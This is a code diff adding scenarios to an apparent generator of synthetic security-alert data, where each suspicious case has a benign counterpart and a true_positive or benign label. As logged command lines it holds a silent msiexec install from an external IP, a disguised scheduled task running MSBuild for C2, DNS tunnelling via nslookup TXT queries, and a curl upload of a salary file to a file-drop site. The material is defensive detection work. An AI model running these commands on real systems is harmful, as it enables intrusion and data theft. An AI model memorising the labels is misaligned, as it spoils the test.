@@ -770,6 +770,110 @@ def coverage_scenarios_m5(b) -> None:
             "all-staff mail tripped a content heuristic.", [rid, s2])
 
 
+# --- Milestone 6 development cases (T0+7; dedicated or quiet hosts, so earlier cases are unaffected) ---
+# msiexec installing from a URL, signed proxy execution (MSBuild) from user-writable paths, DNS tunnelling via
+# nslookup TXT queries, and recurring scheduled jobs, each with a benign counterpart.
+
+def coverage_scenarios_m6(b) -> None:
+    D = 7
+    b.add("DeviceInfo", DeviceName="SRV-SFTP01", DeviceType="Server", Criticality="medium", PrimaryUser="")
+
+    def quiet_net(host, when, proc="svchost.exe"):
+        return b.net(when, host, f"192.0.2.{b.rng.randint(50, 99)}", 443, proc)
+
+    # H45 quiet msiexec install from a bare IP, launched by a script from Downloads.
+    p1 = b.proc(day(D, 10, 0), "WS-ALICE01", "alice.nguyen", "msiexec.exe",
+                "msiexec.exe /i http://203.0.113.240/upd/agent.msi /qn", "wscript.exe",
+                '"C:\\Windows\\System32\\WScript.exe" "C:\\Users\\alice.nguyen\\Downloads\\Invoice_7731.js"')
+    n1 = b.net(day(D, 10, 0, 5), "WS-ALICE01", "203.0.113.240", 80, "msiexec.exe", "http://203.0.113.240/upd/agent.msi")
+    b.alert("H45", "suspicious_process", "Suspicious process launched", "High", day(D, 10, 5),
+            {"host": "WS-ALICE01", "user": upn("alice.nguyen")}, "msiexec.exe installed a package on WS-ALICE01.",
+            "true_positive", "A script from Downloads made msiexec silently install a package straight from a bare "
+            "external IP.", [p1, n1])
+
+    # H46 msiexec installing from the internal software share, started by the management agent.
+    p1 = b.proc(day(D, 11, 0), "WS-BOB01", "SYSTEM", "msiexec.exe",
+                "msiexec.exe /i \\\\SRV-APP01\\software\\pdfreader-24.3.msi /qn", "ccmexec.exe")
+    n1 = quiet_net("WS-BOB01", day(D, 11, 1))
+    b.alert("H46", "suspicious_process", "Suspicious process launched", "Low", day(D, 11, 5),
+            {"host": "WS-BOB01"}, "msiexec.exe installed a package on WS-BOB01.",
+            "benign", "Configuration Manager installing an approved package from the internal software share.",
+            [p1])
+
+    # H47 MSBuild compiling an inline project dropped in C:\Users\Public, via a disguised scheduled task.
+    t1 = b.proc(day(D, 2, 0), "WS-CAROL01", "carol.silva", "schtasks.exe",
+                'schtasks /create /tn "OneDrive Reporting Task" /tr "C:\\Windows\\Microsoft.NET\\Framework64\\'
+                'v4.0.30319\\MSBuild.exe C:\\Users\\Public\\Libraries\\rpt.proj" /sc minute /mo 5 /f', "powershell.exe")
+    p1 = b.proc(day(D, 2, 5), "WS-CAROL01", "carol.silva", "msbuild.exe",
+                "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe C:\\Users\\Public\\Libraries\\rpt.proj",
+                "svchost.exe", "svchost.exe -k netsvcs -p -s Schedule")
+    conns = [b.net(day(D, 2, 5, 300 * i + b.rng.randint(0, 3)), "WS-CAROL01", "203.0.113.241", 443, "msbuild.exe")
+             for i in range(12)]
+    b.alert("H47", "c2_beacon", "Possible C2 beaconing", "Medium", day(D, 3, 5),
+            {"host": "WS-CAROL01", "ip": "203.0.113.241"},
+            "WS-CAROL01 made 12 connections to 203.0.113.241:443 at regular intervals.",
+            "true_positive", "MSBuild builds and runs a project from C:\\Users\\Public every five minutes through a "
+            "task named like OneDrive, and calls out each time: signed-binary proxy execution used for C2.",
+            [t1, p1, conns[0]])
+
+    # H48 a developer's Visual Studio running MSBuild on a solution under C:\src.
+    p1 = b.proc(day(D, 14, 0), "WS-DAN01", "dan.kowalski", "msbuild.exe",
+                "C:\\Program Files\\Microsoft Visual Studio\\2022\\Professional\\MSBuild\\Current\\Bin\\MSBuild.exe "
+                "C:\\src\\orders\\Orders.sln /t:Build /p:Configuration=Debug", "devenv.exe")
+    n1 = quiet_net("WS-DAN01", day(D, 14, 1), "devenv.exe")
+    b.alert("H48", "suspicious_process", "Suspicious process launched", "Low", day(D, 14, 5),
+            {"host": "WS-DAN01", "user": upn("dan.kowalski")}, "MSBuild.exe started on WS-DAN01.",
+            "benign", "Visual Studio building the user's own solution from the source folder.", [p1])
+
+    # H49 nslookup loop tunnelling data out through TXT queries to an outside resolver.
+    alphabet = "0123456789abcdef"
+    qs = []
+    for i in range(20):
+        label = "".join(b.rng.choice(alphabet) for _ in range(48))
+        qs.append(b.proc(day(D, 2, 0, 30 * i), "WS-ERIN01", "erin.tanaka", "nslookup.exe",
+                         f"nslookup -type=txt {label}.d.tunnel-relay.example.net 203.0.113.242", "cmd.exe",
+                         "cmd.exe /c C:\\Users\\Public\\q.cmd"))
+    conns = [b.net(day(D, 2, 0, 30 * i + 1), "WS-ERIN01", "203.0.113.242", 53, "nslookup.exe") for i in range(20)]
+    b.alert("H49", "c2_beacon", "Possible C2 beaconing", "Medium", day(D, 2, 12),
+            {"host": "WS-ERIN01", "ip": "203.0.113.242"},
+            "WS-ERIN01 made 20 connections to 203.0.113.242:53 at regular intervals.",
+            "true_positive", "A batch loop sends TXT lookups with 48-character hex labels directly to an outside "
+            "server every 30 s: DNS tunnelling.", qs[:2] + conns[:1])
+
+    # H50 an admin checking a partner's SPF record with nslookup.
+    p1 = b.proc(day(D, 15, 0), "WS-GRACE01", "grace.lee", "nslookup.exe",
+                "nslookup -type=txt partner-mail.example.org", "cmd.exe")
+    n1 = b.net(day(D, 15, 0, 1), "WS-GRACE01", "192.0.2.53", 53, "nslookup.exe")
+    b.alert("H50", "suspicious_process", "Suspicious process launched", "Low", day(D, 15, 5),
+            {"host": "WS-GRACE01", "user": upn("grace.lee")}, "nslookup.exe started on WS-GRACE01.",
+            "benign", "An admin looking up a partner domain's SPF record; a single, short TXT query.", [p1])
+
+    # H51 nightly curl SFTP upload to the payroll partner, identical every night for two weeks.
+    rows = []
+    for k in range(-13, D + 1):
+        rows.append(b.proc(T0 + timedelta(days=k, hours=1, minutes=30), "SRV-SFTP01", "svc-payroll", "curl.exe",
+                           "curl.exe -T D:\\payroll\\out\\export.csv sftp://sftp.payroll-partner.example.org/in/ "
+                           "--key D:\\keys\\partner_id", "payrollsync.exe"))
+        rows.append(b.net(T0 + timedelta(days=k, hours=1, minutes=30, seconds=5), "SRV-SFTP01", "198.51.100.244", 22,
+                          "curl.exe"))
+    b.alert("H51", "suspicious_process", "Suspicious process launched", "Medium", day(D, 1, 35),
+            {"host": "SRV-SFTP01"}, "curl.exe uploaded a file from SRV-SFTP01 to an external host.",
+            "benign", "The payroll export job: the same upload to the payroll partner at 01:30 every night for "
+            "two weeks.", [rows[-2], rows[0]])
+
+    # H52 a one-off curl upload of HR files from a user's workstation to a file-drop site.
+    p1 = b.proc(day(D, 22, 40), "WS-FRANK01", "frank.mensah", "curl.exe",
+                "curl.exe -T C:\\Users\\frank.mensah\\Documents\\hr_salaries_2026.xlsx "
+                "https://drop.quickshare.example.net/u/8f2k", "powershell.exe")
+    n1 = b.net(day(D, 22, 40, 3), "WS-FRANK01", "203.0.113.243", 443, "curl.exe",
+               "https://drop.quickshare.example.net/u/8f2k")
+    b.alert("H52", "suspicious_process", "Suspicious process launched", "High", day(D, 22, 45),
+            {"host": "WS-FRANK01", "user": upn("frank.mensah")},
+            "curl.exe uploaded a file from WS-FRANK01 to an external host.",
+            "true_positive", "A one-off upload of an HR salary file to an anonymous file-drop site at 22:40; "
+            "nothing like it has run on this host before.", [p1, n1])
+
+
 def datetime_of(row):
     from datetime import datetime
     return datetime.strptime(gd.time_key(row), "%Y-%m-%dT%H:%M:%SZ").replace(tzinfo=gd.UTC)
@@ -784,6 +888,7 @@ def build():
     scenarios(b)
     coverage_scenarios(b)
     coverage_scenarios_m5(b)
+    coverage_scenarios_m6(b)
     return b
 
 
